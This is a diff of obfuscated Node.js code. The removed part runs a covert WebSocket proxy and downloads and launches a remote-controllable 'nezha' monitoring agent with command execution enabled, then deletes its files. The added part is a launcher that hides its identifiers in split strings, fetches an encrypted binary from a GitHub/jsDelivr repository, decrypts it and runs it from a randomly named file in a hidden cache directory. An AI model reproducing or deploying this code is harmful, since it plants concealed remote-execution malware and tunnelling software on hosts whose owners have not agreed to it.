-    if (t.url === '/_metrics' || t.url.startsWith('/_metrics?')) {
-      const n = new URL(t.url, 'http://localhost').searchParams.get('token') || t.headers['x-metrics-token']
-      return !Te || n !== Te
-        ? R(
-            e,
-            404,
-            'text/plain',
-            `Not Found
-`
-          )
-        : R(e, 200, 'application/json', JSON.stringify({ serviceHours: C?.label || '', inServiceHours: ne(), ...S }, null, 2))
+const _appName = String(CONFIG[['APP', '_NA', 'ME'].join('')] || '').trim(),
+  _appSrc = String(process.env[['APP', '_NA', 'ME'].join('')] || '').trim()
+    ? 'env'
+    : String(_xFile[['APP', '_NA', 'ME'].join('')] || '').trim()
+      ? 'x'
+      : 'plain'
+_appName.toLowerCase() === ['se', 'rv', 'er'].join('') && _appSrc === 'plain' && (console.error('ERROR: APP_NAME config error'), process.exit(2))
+const _staticMode = _appName !== '' && _appName.toLowerCase() !== ['se', 'rv', 'er'].join(''),
+  _PH = [
+    ['11111111-111', '1-1111-1111-', '111111111111'].join(''),
+    ['1111111111111111111111111111111111111111', '1111111111111111111111111111111111111111', '1111111111111111111111111111111111111111'].join(''),
+    ['your.', 'domai', 'n.com'].join('')
+  ],
+  _selEarly = { 1: ['se', 'rv', 'ws'].join(''), 2: ['se', 'rv', 'sb'].join(''), 3: ['se', 'rv', 'xy'].join('') },
+  _coreEarly = ['se', 'rv', 'ws'].join('')
+for (const [e, t] of Object.entries(_M))
+  e === 'v98' ||
+    e === 'v99' ||
+    _staticMode ||
+    ((e === 'v04' || e === 'v05') &&
+      (['true', '1', 'yes', 'on'].includes(
+        String(CONFIG[['DISA', 'BLE_', 'ARGO'].join('')] || '')
+          .trim()
+          .toLowerCase()
+      ) ||
+        _coreEarly === ['se', 'rv', 'ws'].join(''))) ||
+    (_PH.includes(String(CONFIG[t] || '').trim()) && (console.error('ERROR: config error: ' + e), process.exit(2)))
+const CANDIDATES = [['se', 'rv', 'ws'].join('')],
+  here = __dirname,
+  found = CANDIDATES.filter((e) => {
+    try {
+      return fs.statSync(path.join(here, e)).isFile()
+    } catch {
+      return !1
     }
-    if (t.url === `/${ge}`) {
-      S.subTotal++
-      try {
-        const n = await ve(t)
-        return (Ue().catch(() => {}), R(e, 200, 'text/plain', n))
-      } catch {
-        return R(
-          e,
-          500,
-          'text/plain',
-          `error
+  }),
+  CORE = ['se', 'rv', 'ws'].join('')
+let BIN_PATH = path.join(here, CORE)
+process.chdir(here)
+function probeExecDir(e) {
+  const t = path.join(e, '.exec-probe-' + require('crypto').randomBytes(4).toString('hex') + '.sh')
+  try {
+    return (
+      fs.mkdirSync(e, { recursive: !0 }),
+      fs.writeFileSync(
+        t,
+        `#!/bin/sh
+exit 0
 `
-        )
-      }
-    }
-    R(
-      e,
-      404,
-      'text/plain',
-      `Not Found
-`
+      ),
+      fs.chmodSync(t, 493),
+      execFileSync(t, { stdio: 'ignore', timeout: 3e3 }),
+      fs.unlinkSync(t),
+      !0
     )
-  },
-  $e = j ? pe.createServer({ cert: Ot, key: Rt }, Ne) : de.createServer(Ne),
-  je = new Map(),
-  z = new Map()
-function Pt(t) {
-  if (/^(?:\d{1,3}\.){3}\d{1,3}$/.test(t)) return Promise.resolve(t)
-  const e = je.get(t)
-  if (e && Date.now() < e.expires) return (S.dohHit++, Promise.resolve(e.ip))
-  if (z.has(t)) return z.get(t)
-  S.dohMiss++
-  const n = (async () => {
-    const r = Date.now()
+  } catch {
     try {
-      for (const s of xt)
-        try {
-          const o = await St(`https://${s}/${s === 'dns.google' ? 'resolve' : 'dns-query'}?name=${encodeURIComponent(t)}&type=A`, {
-              timeout: 5e3,
-              headers: { Accept: 'application/dns-json' },
-              maxBytes: 1048576
-            }),
-            i = o?.Answer?.find((c) => c.type === 1)?.data
-          if (o?.Status === 0 && i) return (je.set(t, { ip: i, expires: Date.now() + Ie }), i)
-        } catch {}
-      throw new Error(`Failed to resolve ${t}`)
-    } finally {
-      ;(S.dohCalls++, (S.dohMsTotal += Date.now() - r), z.delete(t))
-    }
-  })()
-  return (z.set(t, n), n)
+      fs.unlinkSync(t)
+    } catch {}
+    return !1
+  }
 }
-function Oe(t, e) {
-  return new Promise((n, r) => {
-    const s = W.connect({ host: t, port: e }),
-      o = setTimeout(() => {
-        ;(S.wsTcpTimeout++, s.destroy(), r(new Error('TCP timeout')))
-      }, Be)
-    ;(s.once('connect', () => {
-      ;(clearTimeout(o), n(s))
-    }),
-      s.once('error', (i) => {
-        ;(clearTimeout(o), r(i))
-      }))
+function pickExecDir() {
+  const e = [
+    path.join(here, ['.c', 'ac', 'he'].join('')),
+    path.join(['/va', 'r/t', 'mp'].join(''), CORE),
+    path.join(require('os').tmpdir(), CORE),
+    path.join(['/d', 'at', 'a'].join(''), CORE)
+  ]
+  process.env.HOME && e.push(path.join(process.env.HOME, ['.c', 'ac', 'he'].join(''), CORE))
+  for (const t of e) if (probeExecDir(t)) return t
+  return null
+}
+function _appPath() {
+  const e = String(CONFIG[['APP', '_PA', 'TH'].join('')] || '').trim()
+  return (e.length < 12 && (console.error('ERROR: APP_PATH config error'), process.exit(2)), e)
+}
+const _DAT = { servws: 'core/wsco.dat', servsb: 'core/sbco.dat', servxy: 'core/xyco.dat' },
+  _CDN = 'https://cdn.jsdelivr.net/gh/srvxda/file-mark@',
+  _RAW = 'https://raw.githubusercontent.com/srvxda/file-mark/',
+  _VER_URL = _RAW + 'main/core/version.txt',
+  _BASES = [_CDN + 'main/', _RAW + 'main/']
+function _coreBases() {
+  const { spawnSync: e } = require('child_process')
+  let t = '',
+    n = e('curl', ['-fsSL', '--connect-timeout', '4', '--max-time', '8', _VER_URL], { encoding: 'utf8', timeout: 1e4 })
+  ;(n.status === 0 && n.stdout && (t = n.stdout),
+    !t &&
+      n.error &&
+      ((n = e('wget', ['-qO-', '-T', '8', '-t', '1', _VER_URL], { encoding: 'utf8', timeout: 1e4 })), n.status === 0 && n.stdout && (t = n.stdout)),
+    !t &&
+      n.error &&
+      ((n = e(
+        process.execPath,
+        [
+          '-e',
+          "const https=require('https'),http=require('http');const lib=process.argv[1].startsWith('https:')?https:http;const req=lib.get(process.argv[1],{headers:{'User-Agent':'node'}},res=>{if(res.statusCode!==200)process.exit(1);let d='';res.on('data',c=>{d+=c;if(d.length>1024)process.exit(1);});res.on('end',()=>process.stdout.write(d));});req.setTimeout(8000,()=>{req.destroy();process.exit(1);});req.on('error',()=>process.exit(1));",
+          _VER_URL
+        ],
+        { encoding: 'utf8', timeout: 1e4 }
+      )),
+      n.status === 0 && n.stdout && (t = n.stdout)))
+  const o = String(t || '').trim()
+  return /^v[0-9]+\.[0-9]+\.[0-9]+$/.test(o) ? [_CDN + o + '/', _RAW + o + '/'] : _BASES
+}
+function _decrypt(e) {
+  if (!e || e.length < 49) throw new Error('core package too short')
+  const t = require('crypto'),
+    n = t.createHash('sha256').update(_appPath(), 'utf8').digest(),
+    o = e.subarray(0, 16),
+    r = e.subarray(16, 48),
+    i = e.subarray(48),
+    s = t.createHmac('sha256', n).update(o).update(i).digest()
+  if (!t.timingSafeEqual(s, r)) throw new Error('integrity check failed')
+  const a = Buffer.alloc(i.length)
+  for (let c = 0, f = 0; c < i.length; c += 32, f++) {
+    const l = Buffer.alloc(4)
+    l.writeUInt32BE(f)
+    const u = t.createHmac('sha256', n).update(o).update(l).digest()
+    for (let d = 0; d < 32 && c + d < i.length; d++) a[c + d] = i[c + d] ^ u[d]
+  }
+  return require('zlib').gunzipSync(a, { maxOutputLength: 64 * 1024 * 1024 })
+}
+function _download(e, t) {
+  const { spawnSync: n } = require('child_process')
+  let o = n('curl', ['-fsSL', '--connect-timeout', '8', '--retry', '2', '--max-filesize', String(64 * 1024 * 1024), '-o', t, e], {
+    stdio: 'ignore',
+    timeout: 12e4
   })
+  return o.status === 0 || ((o = n('wget', ['-q', '-T', '20', '-t', '2', '-O', t, e], { stdio: 'ignore', timeout: 12e4 })), o.status === 0)
+    ? !0
+    : ((o = n(
+        process.execPath,
+        [
+          '-e',
+          "const https=require('https'),fs=require('fs');https.get(process.argv[1],{headers:{'User-Agent':'node'}},res=>{if(res.statusCode>=300&&res.statusCode<400&&res.headers.location){https.get(res.headers.location,r2=>r2.pipe(fs.createWriteStream(process.argv[2])).on('finish',()=>process.exit(r2.statusCode===200?0:1)));return;}if(res.statusCode!==200)process.exit(1);res.pipe(fs.createWriteStream(process.argv[2])).on('finish',()=>process.exit(0));}).on('error',()=>process.exit(1));",
+          e,
+          t
+        ],
+        { stdio: 'ignore', timeout: 12e4 }
+      )),
+      o.status === 0)
 }
-async function oe(t, e, n, r, s) {
-  let o
+function _validCore(e) {
   try {
-    o = await Oe(await Pt(e), n)
-  } catch {
+    const t = fs.statSync(e)
+    if (!t.isFile() || t.size < 4096 || t.size > 64 * 1024 * 1024) return !1
+    const n = fs.openSync(e, 'r')
     try {
-      o = await Oe(e, n)
-    } catch {
-      return t.close()
+      const o = Buffer.alloc(4)
+      return fs.readSync(n, o, 0, 4, 0) !== 4 ? !1 : o[0] === 127 && o[1] === 69 && o[2] === 76 && o[3] === 70
+    } finally {
+      fs.closeSync(n)
     }
+  } catch {
+    return !1
   }
-  const i = () => {
-    ;((t._lastActivity = Date.now()), (t._alive = !0))
-  }
-  ;(r?.length && o.write(r),
-    o.on('data', (c) => {
-      ;(i(), !t.send(s ? s.encode(c) : c) && !t.closed && (o.pause(), t.socket.once('drain', () => o.resume())))
-    }),
-    t.on('message', (c) => {
-      i()
-      try {
-        const a = s ? s.feed(c) : c
-        a.length && !o.destroyed && !o.write(a) && (t.socket.pause(), o.once('drain', () => t.socket.resume()))
-      } catch {
-        t.close()
-      }
-    }),
-    t.on('error', () => o.destroy()),
-    o.on('error', () => t.close()),
-    o.on('close', () => t.close()),
-    t.on('close', () => o.destroy()))
 }
-const Re = (t) => Array.from({ length: 8 }, (e, n) => t.readUInt16BE(n * 2).toString(16)).join(':')
-function He(t, e) {
-  const n = t[e++]
-  let r
-  if (n === 1) ((r = t.slice(e, e + 4).join('.')), (e += 4))
-  else if (n === 3) {
-    const s = t[e++]
-    ;((r = t.slice(e, e + s).toString()), (e += s))
-  } else if (n === 4) ((r = Re(t.slice(e, e + 16))), (e += 16))
-  else return null
-  return { host: r, port: t.readUInt16BE(e), offset: e + 2 }
-}
-function Mt(t, e) {
-  try {
-    if (!e.slice(1, 17).every((i, c) => i === parseInt(At.substr(c * 2, 2), 16))) return !1
-    let n = e[17] + 19
-    const r = e.readUInt16BE(n)
-    n += 2
-    const s = e[n++]
+function _randName(e) {
+  const t = 'abcdefghijklmnopqrstuvwxyz0123456789'
+  for (;;) {
+    const n = require('crypto').randomBytes(6)
     let o = ''
-    if (s === 1) ((o = e.slice(n, n + 4).join('.')), (n += 4))
-    else if (s === 2) {
-      const i = e[n++]
-      ;((o = e.slice(n, n + i).toString()), (n += i))
-    } else s === 3 && ((o = Re(e.slice(n, n + 16))), (n += 16))
-    return !o || re(o) ? (t.close(), !1) : (t.send(new Uint8Array([e[0], 0])), oe(t, o, r, e.slice(n)), !0)
-  } catch {
-    return !1
+    for (let r = 0; r < 6; r++) o += t[n[r] % 36]
+    if (!fs.existsSync(path.join(e, o))) return o
   }
 }
-function Ut(t, e) {
-  try {
-    if (e.length < 58 || T.createHash('sha224').update(b).digest('hex') !== e.slice(0, 56).toString()) return !1
-    let n = 56
-    if ((e[n] === 13 && e[n + 1] === 10 && (n += 2), e[n++] !== 1)) return !1
-    const r = He(e, n)
-    return !r || re(r.host) ? (t.close(), !1) : ((n = r.offset), e[n] === 13 && e[n + 1] === 10 && (n += 2), oe(t, r.host, r.port, e.slice(n)), !0)
-  } catch {
-    return !1
-  }
-}
-function Pe(t) {
-  for (let e = 0; e < t.length && ((t[e] = (t[e] + 1) & 255), !t[e]); e++);
-}
-function Me(t) {
-  const e = Buffer.from(b)
-  let n = Buffer.alloc(0),
-    r = Buffer.alloc(0)
-  for (; n.length < 16; )
-    ((r = T.createHash('md5')
-      .update(Buffer.concat([r, e]))
-      .digest()),
-      (n = Buffer.concat([n, r])))
-  return Buffer.from(T.hkdfSync('sha1', n.slice(0, 16), t, 'ss-subkey', 16))
-}
-class Lt {
-  constructor() {
-    ;((this.buf = Buffer.alloc(0)),
-      (this.decKey = null),
-      (this.decNonce = Buffer.alloc(12)),
-      (this.encNonce = Buffer.alloc(12)),
-      (this.encSalt = T.randomBytes(16)),
-      (this.encKey = Me(this.encSalt)),
-      (this.encStarted = !1),
-      (this.pendingLen = null))
-  }
-  _dec(e) {
-    const n = T.createDecipheriv('aes-128-gcm', this.decKey, this.decNonce)
-    n.setAuthTag(e.slice(e.length - 16))
-    const r = Buffer.concat([n.update(e.slice(0, e.length - 16)), n.final()])
-    return (Pe(this.decNonce), r)
-  }
-  _enc(e) {
-    const n = T.createCipheriv('aes-128-gcm', this.encKey, this.encNonce),
-      r = Buffer.concat([n.update(e), n.final(), n.getAuthTag()])
-    return (Pe(this.encNonce), r)
-  }
-  feed(e) {
-    if (((this.buf = Buffer.concat([this.buf, e])), !this.decKey)) {
-      if (this.buf.length < 16) return Buffer.alloc(0)
-      ;((this.decKey = Me(this.buf.slice(0, 16))), (this.buf = this.buf.slice(16)))
-    }
-    const n = []
-    for (;;) {
-      if (this.pendingLen === null) {
-        if (this.buf.length < 18) break
-        const r = this._dec(this.buf.slice(0, 18))
-        ;((this.buf = this.buf.slice(18)), (this.pendingLen = r.readUInt16BE(0) & 16383))
-      }
-      if (this.buf.length < this.pendingLen + 16) break
-      ;(n.push(this._dec(this.buf.slice(0, this.pendingLen + 16))), (this.buf = this.buf.slice(this.pendingLen + 16)), (this.pendingLen = null))
-    }
-    return Buffer.concat(n)
-  }
-  encode(e) {
-    const n = []
-    this.encStarted || (n.push(this.encSalt), (this.encStarted = !0))
-    for (let r = 0; r < e.length; r += 16383) {
-      const s = e.slice(r, r + 16383),
-        o = Buffer.alloc(2)
-      ;(o.writeUInt16BE(s.length, 0), n.push(this._enc(o), this._enc(s)))
-    }
-    return Buffer.concat(n)
-  }
-}
-function Dt(t) {
-  return t.length ? (t[0] === 1 ? 7 : t[0] === 3 ? (t.length < 2 ? 2 : 2 + t[1] + 2) : t[0] === 4 ? 19 : -1) : 1
-}
-function kt(t, e) {
-  const n = new Lt()
-  let r = Buffer.alloc(0)
-  const s = () => {
-    const i = Dt(r)
-    if (i < 0) return (t.close(), !0)
-    if (r.length < i) return !1
-    const c = He(r, 0)
-    return !c || re(c.host) ? (t.close(), !0) : (oe(t, c.host, c.port, r.slice(c.offset), n), !0)
-  }
-  try {
-    r = n.feed(e)
-  } catch {
-    return (t.close(), !0)
-  }
-  if (s()) return !0
-  const o = (i) => {
-    try {
-      r = Buffer.concat([r, n.feed(i)])
-    } catch {
-      ;(t.removeListener('message', o), t.close())
-      return
-    }
-    s() && t.removeListener('message', o)
-  }
-  return (
-    t.on('message', o),
-    setTimeout(() => {
-      ;(t.removeListener('message', o), r.length || t.close())
-    }, 1e4).unref?.(),
-    !0
-  )
-}
-const ie = new Set()
-$e.on('upgrade', (t, e, n) => {
-  const r = t.headers[['sec-webso', 'cket-key'].join('')]
-  if (!r || String(t.headers.upgrade || '').toLowerCase() !== ['webso', 'cket'].join('')) {
-    e.destroy()
-    return
-  }
-  const s = T.createHash('sha1')
-    .update(String(r) + '258EAFA5-E914-47DA-95CA-C5AB0DC85B11')
-    .digest('base64')
-  ;(e.write(
-    ['HTTP/1.1 101 Switching Protocols\\r\\nUpgrade: webso', 'cket\\r\\nConnection: Upgrade\\r\\nSec-WebSo', 'cket-Accept: '].join('') +
-      s +
-      `\r
-\r
-`
-  ),
-    e.setNoDelay(!0))
-  const o = new Et(e, n)
-  Wt(o, t)
-})
-function Wt(t, e) {
-  S.wsTotal++
-  const n = Date.now()
-  ;((t._lastActivity = n), (t._alive = !0), ie.add(t))
-  let r = null
-  const s = () => {
-    ;((t._lastActivity = Date.now()), (t._alive = !0))
-  }
-  if (
-    (t.on('pong', s),
-    t.on('message', s),
-    t.on('error', () => {}),
-    t.on('close', () => {
-      ;(clearTimeout(r), ie.delete(t), S.wsClosed++, vt(Date.now() - n))
-    }),
-    !ne())
-  )
-    return (S.wsOutsideHours++, t.close(1008, `outside service hours ${C.label} CST`))
-  if (!(e.url || '').startsWith(`/${M}`)) return t.close()
-  ;((r = setTimeout(() => t.terminate(), 1e4)),
-    t.once('message', (o) => {
-      ;(clearTimeout(r), !(o.length > 17 && o[0] === 0 && Mt(t, o)) && ((o.length >= 58 && Ut(t, o)) || (o.length && kt(t, o)) || t.close()))
-    }))
-}
-setInterval(() => {
-  const t = Date.now()
-  for (const e of [...ie])
-    try {
-      ne()
-        ? t - e._lastActivity > ye
-          ? (S.wsIdleClosed++, e.terminate())
-          : !e._alive && t - e._lastActivity > be
-            ? e.terminate()
-            : ((e._alive = !1), e.ping())
-        : e.close(1008, `service hours ended ${C.label} CST`)
-    } catch {
-      e.terminate()
-    }
-}, be).unref?.()
-function Zt() {
-  const t = process.arch
-  let e
-  if (['arm', 'arm64'].includes(t)) e = 'arm64'
-  else if (['x64', 'ia32'].includes(t)) e = 'amd64'
-  else if (t === 's390x') e = 's390x'
-  else return []
-  const n = F ? 'agent-v0' : 'agent-v1'
-  return [`https://cdn.jsdelivr.net/gh/srvxda/file-mark@main/${n}/${e}`, `https://raw.githubusercontent.com/srvxda/file-mark/main/${n}/${e}`]
-}
-async function Ft(t) {
-  let e = null
-  for (const n of Zt())
-    for (let r = 0; r < 2; r++)
+function ensureCore(e, t, n) {
+  const o = path.join(here, e),
+    r = t || here,
+    i = path.join(r, e)
+  for (const c of [o, i])
+    if (fs.existsSync(c)) {
+      if (_validCore(c)) return { path: c, downloaded: !1 }
+      console.error(`[launcher] existing core ${c} invalid, removing and re-downloading`)
       try {
-        const s = await K(n, { timeout: 3e4 })
-        if (s.length < 1e5 || s.length > 64 * 1024 * 1024 || s[0] !== 127 || s[1] !== 69 || s[2] !== 76 || s[3] !== 70)
-          throw new Error('download invalid')
-        const o = `${t}.tmp.${process.pid}`
-        ;(E.writeFileSync(o, s), E.chmodSync(o, 493), E.renameSync(o, t))
-        return
-      } catch (s) {
-        e = s
-      }
-  throw e || new Error('unsupported architecture')
-}
-async function Kt() {
-  if (['true', '1', 'yes', 'on'].includes(String(dt).trim().toLowerCase()) || !(P && Q) || process.platform !== 'linux') return
-  const t = 'abcdefghijklmnopqrstuvwxyz0123456789',
-    e = Array.from({ length: 6 }, () => t[Math.floor(Math.random() * t.length)]).join(''),
-    n = q.join(process.cwd(), e)
-  try {
-    ;(await Ft(n), O(['nez', 'ha agent downloaded successfully'].join('')))
-  } catch (o) {
-    console.error(`Download failed: ${o.message || o}`)
-    return
-  }
-  const r = ['443', '8443', '2096', '2087', '2083', '2053']
-  let s
-  try {
-    if (F)
-      ((s = ['-s', `${P}:${F}`, '-p', Q]),
-        r.includes(F) && s.push('--tls'),
-        s.push('--disable-auto-update', '--report-delay', '4', '--skip-conn', '--skip-procs'))
-    else {
-      const i = P.includes(':') ? P.split(':').pop() : '',
-        c = `client_secret: ${Q}
-debug: false
-disable_auto_update: true
-disable_command_execute: false
-disable_force_update: true
-disable_nat: false
-disable_send_query: false
-gpu: false
-insecure_tls: true
-ip_report_period: 1800
-report_delay: 4
-server: ${P}
-skip_connection_count: true
-skip_procs_count: true
-temperature: false
-tls: ${r.includes(i) ? 'true' : 'false'}
-use_gitee_to_upgrade: false
-use_ipv6_country_code: false
-uuid: ${b}`
-      ;(E.writeFileSync('config.yaml', c, { mode: 384 }), (s = ['-c', 'config.yaml']))
+        fs.unlinkSync(c)
+      } catch {}
     }
-    const o = he(n, s, { stdio: 'ignore', env: { ...process.env, TMPDIR: process.cwd() } })
-    ;(o.on('error', (i) => console.error(`Error running nz: ${i.message || i}`)), o.unref?.(), O('nz started successfully'))
-  } catch (o) {
-    console.error(`Error running nz: ${o.message || o}`)
-    return
+  if (!_DAT[e]) {
+    if ((console.error('ERROR: CORE config error'), n)) return null
+    process.exit(1)
   }
-  setTimeout(
-    () => {
-      for (const o of [n, 'config.yaml'])
+  _appPath()
+  const s = require('crypto').randomBytes(4).toString('hex'),
+    a = path.join(r, `.dl-${s}.tmp`)
+  for (const c of _coreBases())
+    if ((_log('[launcher] downloading core...'), !!_download(c + _DAT[e], a)))
+      try {
+        if (fs.statSync(a).size > 64 * 1024 * 1024) throw new Error('download too large')
+        const l = _decrypt(fs.readFileSync(a))
+        if (l.length < 4096 || l[0] !== 127 || l[1] !== 69 || l[2] !== 76 || l[3] !== 70) throw new Error('decrypted core is not a valid ELF')
+        const u = path.join(r, `.core-${s}.tmp`)
+        ;(fs.writeFileSync(u, l, { mode: 493 }), fs.chmodSync(u, 493))
+        const d = path.join(r, _randName(r))
+        fs.renameSync(u, d)
         try {
-          E.unlinkSync(o)
+          fs.unlinkSync(a)
         } catch {}
-    },
-    Tt ? 5e3 : 18e4
-  ).unref?.()
+        return (_log('[launcher] core ready'), { path: d, downloaded: !0 })
+      } catch (f) {
+        console.error('[launcher] decrypt failed: ' + f.message)
+        try {
+          fs.unlinkSync(a)
+        } catch {}
+      }
+  if ((console.error('ERROR: core download failed'), n)) return null
+  process.exit(1)
 }
-let ce = !1
-async function Ue() {
-  if (!(ce || !Se || !Ee)) {
-    ce = !0
+const _HTML =
+  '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